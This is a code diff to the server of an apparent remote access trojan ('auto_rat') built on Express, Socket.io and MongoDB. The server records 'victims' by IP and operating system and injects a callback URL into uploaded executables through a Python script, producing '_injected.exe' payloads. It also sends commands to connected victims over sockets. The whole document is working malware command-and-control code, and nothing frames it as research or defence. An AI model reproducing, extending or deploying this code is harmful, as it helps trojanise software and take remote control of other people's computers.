@@ -1,4 +1,3 @@
-// server.js
 const express = require('express');
 const http = require('http');
 const { Server } = require('socket.io');
@@ -6,19 +5,18 @@ const mongoose = require('mongoose');
 const multer = require('multer');
 const { exec } = require('child_process');
 const path = require('path');
-const fs = require('fs');
+require('dotenv').config();
 
 const app = express();
 const server = http.createServer(app);
-const io = new Server(server, {
-  cors: { origin: "*" } 
-});
+const io = new Server(server, { cors: { origin: "*" } });
 
 // MongoDB Connection
 mongoose.connect(process.env.MONGO_URI || 'mongodb://localhost:27017/auto_rat', {
   useNewUrlParser: true,
   useUnifiedTopology: true
-});
+}).then(() => console.log("MongoDB Connected"))
+  .catch(err => console.log(err));
 
 // Schema
 const VictimSchema = new mongoose.Schema({
@@ -27,14 +25,13 @@ const VictimSchema = new mongoose.Schema({
   os: String,
   ip: String,
   lastSeen: { type: Date, default: Date.now },
-  status: { type: String, default: 'Active' },
-  commands: [{ type: String }]
+  status: { type: String, default: 'Active' }
 });
 const Victim = mongoose.model('Victim', VictimSchema);
 
-// Multer Setup for Uploads
+// Multer Setup
 const storage = multer.diskStorage({
-  destination: './uploads/',
+  destination: './payloads/',
   filename: (req, file, cb) => {
     cb(null, Date.now() + '-' + file.originalname);
   }
@@ -42,7 +39,7 @@ const storage = multer.diskStorage({
 const upload = multer({ storage });
 
 app.use(express.json());
-app.use('/uploads', express.static('uploads'));
+app.use('/uploads', express.static('payloads'));
 
 // Routes
 app.post('/upload', upload.single('file'), async (req, res) => {
@@ -50,17 +47,14 @@ app.post('/upload', upload.single('file'), async (req, res) => {
   
   const payloadPath = path.join(__dirname, 'payloads', `${Date.now()}_injected.exe`);
   
-  // Use the SOCKET_IO_URL from environment variables
-  const targetUrl = process.env.SOCKET_IO_URL || 'ws://localhost:3000';
-
-  exec(`python3 ${path.join(__dirname, 'inject_payload.py')} ${req.file.path} ${targetUrl} ${payloadPath}`, (error, stdout, stderr) => {
+  exec(`python3 ${path.join(__dirname, 'inject_payload.py')} ${req.file.path} ${process.env.SOCKET_IO_URL || 'ws://localhost:3000'} ${payloadPath}`, (error, stdout, stderr) => {
     if (error) {
       console.error(`Injection error: ${error.message}`);
       return res.status(500).send('Injection failed');
     }
     res.json({ 
       message: 'Payload generated successfully', 
-      downloadUrl: `/payloads/${path.basename(payloadPath)}` 
+      downloadUrl: `/uploads/${path.basename(payloadPath)}` 
     });
   });
 });
@@ -79,11 +73,6 @@ app.post('/commands/:id', async (req, res) => {
 
   io.to(victim.socketId).emit('receive-command', command);
   res.json({ success: true });
-});
-
-// Health check for Render/Netlify integration
-app.get('/health', (req, res) => {
-  res.json({ status: 'ok' });
 });
 
 // Socket.io Handling
@@ -119,13 +108,7 @@ io.on('connection', (socket) => {
       io.emit('update-victims');
     }
   });
-
-  socket.on('victim-report', (data) => {
-    console.log(`Report from ${socket.id}:`, data);
-  });
 });
 
 const PORT = process.env.PORT || 3000;
-server.listen(PORT, () => {
-  console.log(`Server running on port ${PORT}`);
-});
+server.listen(PORT, () => console.log(`Server running on port ${PORT}`));
